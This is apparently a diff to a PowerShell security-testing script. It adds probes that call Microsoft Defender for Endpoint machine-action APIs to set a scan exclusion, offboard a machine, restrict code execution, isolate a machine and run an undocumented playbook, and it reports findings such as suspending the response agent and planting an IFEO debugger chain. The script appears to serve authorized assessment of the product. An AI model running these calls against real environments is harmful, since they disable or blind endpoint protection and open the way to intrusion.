@@ -657,7 +657,7 @@ function Run-InjectionTest {
     Start-Sleep $Script:ExecDelay
     $trCode = @"
 `$trDir = 'C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs'
-`$cutoff = (Get-Date).AddSeconds(-60)
+`$cutoff = (Get-Date).AddSeconds(-120)
 `$recent = Get-ChildItem `$trDir -Filter 'PSScript_Transcript_*.txt' -EA SilentlyContinue | Where-Object { `$_.LastWriteTime -gt `$cutoff } | Sort-Object LastWriteTime -Descending
 if (`$recent.Count -gt 1) {
     `$target = `$recent[1]
@@ -1705,8 +1705,88 @@ try {
 Write-Output "USER=$(whoami)"
 '@
 
+    # 14.13 — RunCustomPlaybook (undocumented action)
+    Write-Host '[TEST] 14.13_custom_playbook ...'
+    Start-Sleep $Script:ExecDelay
+    Ensure-Token
+    try {
+        $body = @{Comment='probe';PlaybookId='00000000-0000-0000-0000-000000000000'} | ConvertTo-Json
+        $r = Invoke-WebRequest -Uri "$Script:BaseUrl/machines/$MidPrimary/runCustomPlaybook" -Headers $Script:Headers -Method POST -Body $body -ContentType 'application/json' -UseBasicParsing -EA Stop
+        $Script:Results['14.13_custom_playbook'] = @{ Status = "HTTP_$([int]$r.StatusCode)"; Output = "PLAYBOOK_ACCEPTED SIZE=$($r.Content.Length)"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    } catch {
+        $code = if ($_.Exception.Response) { [int]$_.Exception.Response.StatusCode } else { 0 }
+        $eb = ''; try { $s = $_.Exception.Response.GetResponseStream(); $rd = New-Object System.IO.StreamReader($s); $eb = $rd.ReadToEnd() } catch {}
+        $Script:Results['14.13_custom_playbook'] = @{ Status = "HTTP_$code"; Output = "ERR=$($eb.Substring(0,[Math]::Min(200,$eb.Length)))"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    }
+    Write-Host "  $($Script:Results['14.13_custom_playbook'].Status)"
+
+    # 14.14 — SetExclusion (set Defender exclusion via API)
+    Write-Host '[TEST] 14.14_set_exclusion ...'
+    Start-Sleep $Script:ExecDelay
+    Ensure-Token
+    try {
+        $body = @{Comment='probe';ExclusionType='Path';Value='C:\Windows\Temp\probe_exclusion_test'} | ConvertTo-Json
+        $r = Invoke-WebRequest -Uri "$Script:BaseUrl/machines/$MidPrimary/setExclusion" -Headers $Script:Headers -Method POST -Body $body -ContentType 'application/json' -UseBasicParsing -EA Stop
+        $Script:Results['14.14_set_exclusion'] = @{ Status = "EXCLUSION_ACCEPTED_$([int]$r.StatusCode)"; Output = "SIZE=$($r.Content.Length)"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    } catch {
+        $code = if ($_.Exception.Response) { [int]$_.Exception.Response.StatusCode } else { 0 }
+        $eb = ''; try { $s = $_.Exception.Response.GetResponseStream(); $rd = New-Object System.IO.StreamReader($s); $eb = $rd.ReadToEnd() } catch {}
+        $Script:Results['14.14_set_exclusion'] = @{ Status = "HTTP_$code"; Output = "ERR=$($eb.Substring(0,[Math]::Min(200,$eb.Length)))"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    }
+    Write-Host "  $($Script:Results['14.14_set_exclusion'].Status)"
+
+    # 14.15 — OffBoard probe (can we offboard a machine?)
+    Write-Host '[TEST] 14.15_offboard_probe ...'
+    Start-Sleep $Script:ExecDelay
+    Ensure-Token
+    try {
+        $body = @{Comment='probe_only_do_not_offboard'} | ConvertTo-Json
+        $r = Invoke-WebRequest -Uri "$Script:BaseUrl/machines/$MidPrimary/offboard" -Headers $Script:Headers -Method POST -Body $body -ContentType 'application/json' -UseBasicParsing -EA Stop
+        $Script:Results['14.15_offboard_probe'] = @{ Status = "OFFBOARD_ACCEPTED_$([int]$r.StatusCode)"; Output = "CRITICAL_OFFBOARD_WORKS"; Note = 'Machine offboarding via API - CRITICAL finding'; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    } catch {
+        $code = if ($_.Exception.Response) { [int]$_.Exception.Response.StatusCode } else { 0 }
+        $eb = ''; try { $s = $_.Exception.Response.GetResponseStream(); $rd = New-Object System.IO.StreamReader($s); $eb = $rd.ReadToEnd() } catch {}
+        $Script:Results['14.15_offboard_probe'] = @{ Status = "HTTP_$code"; Output = "ERR=$($eb.Substring(0,[Math]::Min(200,$eb.Length)))"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    }
+    Write-Host "  $($Script:Results['14.15_offboard_probe'].Status)"
+
+    # 14.16 — RestrictCodeExecution probe
+    Write-Host '[TEST] 14.16_restrict_code ...'
+    Start-Sleep $Script:ExecDelay
+    Ensure-Token
+    try {
+        $body = @{Comment='probe_only'} | ConvertTo-Json
+        $r = Invoke-WebRequest -Uri "$Script:BaseUrl/machines/$MidPrimary/restrictCodeExecution" -Headers $Script:Headers -Method POST -Body $body -ContentType 'application/json' -UseBasicParsing -EA Stop
+        $Script:Results['14.16_restrict_code'] = @{ Status = "RESTRICT_ACCEPTED_$([int]$r.StatusCode)"; Output = "RESTRICT_CODE_WORKS"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    } catch {
+        $code = if ($_.Exception.Response) { [int]$_.Exception.Response.StatusCode } else { 0 }
+        $eb = ''; try { $s = $_.Exception.Response.GetResponseStream(); $rd = New-Object System.IO.StreamReader($s); $eb = $rd.ReadToEnd() } catch {}
+        $Script:Results['14.16_restrict_code'] = @{ Status = "HTTP_$code"; Output = "ERR=$($eb.Substring(0,[Math]::Min(200,$eb.Length)))"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    }
+    Write-Host "  $($Script:Results['14.16_restrict_code'].Status)"
+
+    # 14.17 — Isolate probe (can we isolate a machine?)
+    Write-Host '[TEST] 14.17_isolate_probe ...'
+    Start-Sleep $Script:ExecDelay
+    Ensure-Token
+    try {
+        $body = @{Comment='probe_only_do_not_isolate';IsolationType='Selective'} | ConvertTo-Json
+        $r = Invoke-WebRequest -Uri "$Script:BaseUrl/machines/$MidPrimary/isolate" -Headers $Script:Headers -Method POST -Body $body -ContentType 'application/json' -UseBasicParsing -EA Stop
+        $Script:Results['14.17_isolate_probe'] = @{ Status = "ISOLATE_ACCEPTED_$([int]$r.StatusCode)"; Output = "CRITICAL_ISOLATE_WORKS"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+        # IMMEDIATELY cancel if accepted
+        try {
+            $actionId = (ConvertFrom-Json $r.Content).id
+            Invoke-RestMethod -Uri "$Script:BaseUrl/machineActions/$actionId/cancel" -Method POST -Headers $Script:Headers -Body '{"Comment":"cancel_probe"}' -ContentType 'application/json' | Out-Null
+        } catch {}
+    } catch {
+        $code = if ($_.Exception.Response) { [int]$_.Exception.Response.StatusCode } else { 0 }
+        $eb = ''; try { $s = $_.Exception.Response.GetResponseStream(); $rd = New-Object System.IO.StreamReader($s); $eb = $rd.ReadToEnd() } catch {}
+        $Script:Results['14.17_isolate_probe'] = @{ Status = "HTTP_$code"; Output = "ERR=$($eb.Substring(0,[Math]::Min(200,$eb.Length)))"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    }
+    Write-Host "  $($Script:Results['14.17_isolate_probe'].Status)"
+
 } else {
-    for ($i = 1; $i -le 12; $i++) { $Script:Results["14.$('{0:D2}' -f $i)_expansion"] = @{ Status = 'SKIP_NO_VEHICLE'; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
+    for ($i = 1; $i -le 17; $i++) { $Script:Results["14.$('{0:D2}' -f $i)_expansion"] = @{ Status = 'SKIP_NO_VEHICLE'; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
 }
 
 # ============================================================
@@ -1763,6 +1843,9 @@ if ($Script:Results['14.06_ifeo'].Status -match 'PASS') { Write-Host '  [NEW]   
 if ($Script:Results['14.09_odata_depth'].Status -match 'ODATA') { Write-Host '  [NEW]      F69: OData injection depth - tenant-wide data exposure' }
 if ($Script:Results['14.10_senseir_suspend'].Status -match 'PASS') { Write-Host '  [NEW]      F70: SenseIR suspendable from LR session' }
 if ($Script:Results['14.12_ifeo_chain'].Status -match 'PASS') { Write-Host '  [NEW]      F66+: IFEO debugger chain - planted and cleaned' }
+if ($Script:Results['14.13_custom_playbook'].Status -match '200|201') { Write-Host '  [CRITICAL] Undocumented RunCustomPlaybook endpoint accessible!' }
+if ($Script:Results['14.15_offboard_probe'].Status -match '200|201') { Write-Host '  [CRITICAL] Machine offboarding via API accepted!' }
+if ($Script:Results['14.17_isolate_probe'].Status -match '200|201') { Write-Host '  [HIGH]     Machine isolation via API accepted (cancelled immediately)!' }
 # Execution methods summary
 $methodsPassed = ($Script:Results.Keys | Where-Object { $_ -match '^11\.' -and $Script:Results[$_].Status -match 'PASS' }).Count
 Write-Host "  [METHODS]  $methodsPassed/20 direct execution methods confirmed (Section 11)"
